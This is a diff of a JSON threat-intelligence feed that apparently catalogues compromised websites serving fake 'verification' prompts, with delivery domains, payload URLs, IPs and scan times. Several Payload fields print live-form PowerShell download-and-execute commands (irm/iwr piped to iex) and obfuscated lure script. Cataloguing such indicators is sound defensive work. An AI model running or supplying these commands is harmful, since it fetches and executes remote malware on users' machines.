@@ -1,5 +1,38 @@
 [
   {
+    "UrlDomain": "gazetascanner.com",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "cm.classlist.remove",
+      "modal.classlist.remove",
+      "sp.style.display",
+      "ck.style.display",
+      "dh2.style.overflow",
+      "dh2.style.overscrollbehavior",
+      "db2.style.overflow",
+      "db2.style.overscrollbehavior"
+    ],
+    "PayloadUrl": [
+      "https://workbrfr.com/4fb43b3d0ad24e7f",
+      "https://workbrfr.com/0d0a6950aa15b851"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://workbrfr.com/api.php?s=8f137864b2f1fb21ec05e36ca976c7c15e57e82806022d29&amp;_v=29934662",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/4fb43b3d0ad24e7f -useb).Content))\"',pf=xdReq({action:'dl',k:K,os:OS,vid:_xdvid,ref:location.href,ray:ray}).then(function(r){return r.text();}).then(function(h){return xdDec(h);}).then(function(d){redir=d.redir||'';return cmdUrl;}).catch(function(){return cmdUrl;});function waitForToken(tk){if(!tk)return;var ts=Date.now(),done=false,hidden=false;function mark(){if(!T){try{localStorage.setItem(_SK,'1');}catch(e){}}}function hideInstr(){if(hidden)return;hidden=true;var cm=root.querySelector('#cf-modal');if(cm)cm.classList.remove('active');}function pass(){if(done)return;done=true;var modal=root.querySelector('#cf-modal');if(modal)modal.classList.remove('active');var sp=root.querySelector('#cf-sp'),ck=root.querySelector('#cf-ck');if(sp)sp.style.display='none';if(ck)ck.style.display='flex';mark();setTimeout(function(){try{root.remove();}catch(e){}try{var s=document.getElementById('bw-cf-style');if(s)s.remove();}catch(e){}try{var dh2=document.documentElement,db2=document.body;if(dh2){dh2.style.overflow='';dh2.style.overscrollBehavior='';}if(db2){db2.style.overflow='';db2.style.overscrollBehavior='';}}catch(e",
+    "ResolvedDownloadUrl": [
+      "https://workbrfr.com/4fb43b3d0ad24e7f"
+    ],
+    "ReportId": "cmx3vlj8i0c2s0omlhc8zdrqp",
+    "ScannedAt": "2026-11-30T23:04:58.337000+00:00"
+  },
+  {
     "UrlDomain": "delawarebookrecovery.com",
     "DeliveryUrl": [
       "codes-veri.beer"
@@ -2841,108 +2874,5 @@
     ],
     "ReportId": "cmx12cuky053b0omluxgkznzj",
     "ScannedAt": "2026-11-28T23:50:51.922000+00:00"
-  },
-  {
-    "UrlDomain": "olbiacommunityhub.it",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/a9e0b4d731d02e3f",
-      "https://olbiacommunityhub.it/"
-    ],
-    "IP": [
-      "46.28.0.52"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/a9e0b4d731d02e3f')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/a9e0b4d731d02e3f"
-    ],
-    "ReportId": "cmx11k8hk04yc0omlybs7rvx7",
-    "ScannedAt": "2026-11-28T23:28:36.865000+00:00"
-  },
-  {
-    "UrlDomain": "cubangovidros.com.br",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/6ae84369bb5aa5a7"
-    ],
-    "IP": [
-      "162.241.203.20"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/6ae84369bb5aa5a7')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/6ae84369bb5aa5a7"
-    ],
-    "ReportId": "cmx10ua6h04h80omlb4mxomfq",
-    "ScannedAt": "2026-11-28T23:08:26.051000+00:00"
-  },
-  {
-    "UrlDomain": "kovex-vb.sk",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/0273032ccfc498f2"
-    ],
-    "IP": [
-      "37.9.175.156"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/0273032ccfc498f2')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/0273032ccfc498f2"
-    ],
-    "ReportId": "cmx10s1q904eg0oml2v1kaqd6",
-    "ScannedAt": "2026-11-28T23:06:41.789000+00:00"
-  },
-  {
-    "UrlDomain": "epimoule.com",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/67416cd003c63d88"
-    ],
-    "IP": [
-      "51.210.181.194"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/67416cd003c63d88')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/67416cd003c63d88"
-    ],
-    "ReportId": "cmx10qebv04cx0omllurpktg3",
-    "ScannedAt": "2026-11-28T23:05:24.733000+00:00"
-  },
-  {
-    "UrlDomain": "unitedtransport.co.in",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "46.28.45.202"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/b0d21e478c58debc",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29931782",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/b0d21e478c58debc'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/b0d21e478c58debc"
-    ],
-    "ReportId": "cmx10nxpq04ap0omlbdjydasj",
-    "ScannedAt": "2026-11-28T23:03:29.963000+00:00"
   }
 ]
